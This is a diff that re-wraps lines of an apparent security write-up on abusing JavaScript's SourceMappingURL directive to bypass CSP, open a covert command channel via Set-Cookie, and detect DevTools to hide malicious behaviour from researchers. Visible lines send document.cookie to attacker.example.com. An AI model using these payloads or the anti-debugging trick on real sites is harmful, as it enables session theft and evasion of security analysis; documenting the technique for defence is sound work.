@@ -2,7 +2,12 @@
 
 ## Overview
 
-JavaScript's `//# SourceMappingURL` directive fires network request that bypasses `default-src`, `connect-src`, and `script-src` CSP directives entirely. Request invisible in DevTools Network panel, can downgrade from HTTPS to HTTP regardless of `upgrade-insecure-requests`, and receive data back via `Set-Cookie` — creating covert bidirectional channel. Because request only fires when DevTools are open, also useful as anti-debugging detection.
+JavaScript's `//# SourceMappingURL` directive fires network request that
+bypasses `default-src`, `connect-src`, and `script-src` CSP directives entirely.
+Request invisible in DevTools Network panel, can downgrade from HTTPS to HTTP
+regardless of `upgrade-insecure-requests`, and receive data back via
+`Set-Cookie` — creating covert bidirectional channel. Because request only fires
+when DevTools are open, also useful as anti-debugging detection.
 
 ## Indicators of Vulnerability
 
@@ -79,7 +84,9 @@ smap('http://attacker.example.com/command', { session: document.cookie });
 
 ### Step 5 — Anti-Debug Detection
 
-SourceMappingURL fires only when DevTools open → request to attacker server when researcher opens DevTools → server sets cookie → client-side code suppresses malicious behavior → researcher sees only benign activity.
+SourceMappingURL fires only when DevTools open → request to attacker server when
+researcher opens DevTools → server sets cookie → client-side code suppresses
+malicious behavior → researcher sees only benign activity.
 
 ## Example Requests and Responses
 
@@ -108,8 +115,11 @@ Set-Cookie: SMAP_COMMAND=fetch('https://attacker.example.com/data?t='+document.c
 
 ## Key Takeaways
 
-- `//# SourceMappingURL` exempt from CSP enforcement — bypasses `default-src`, `connect-src`, `script-src`.
+- `//# SourceMappingURL` exempt from CSP enforcement — bypasses `default-src`,
+  `connect-src`, `script-src`.
 - Invisible in DevTools Network panel — covert exfil channel.
-- `Set-Cookie` from source map endpoint = bidirectional C2 w/o script-level response handling.
-- DevTools-gating = limitation for general exfil but exploitable as anti-debugging detection against researchers.
+- `Set-Cookie` from source map endpoint = bidirectional C2 w/o script-level
+  response handling.
+- DevTools-gating = limitation for general exfil but exploitable as
+  anti-debugging detection against researchers.
 - Severity: P2 combined w/ existing XSS against strict CSP.
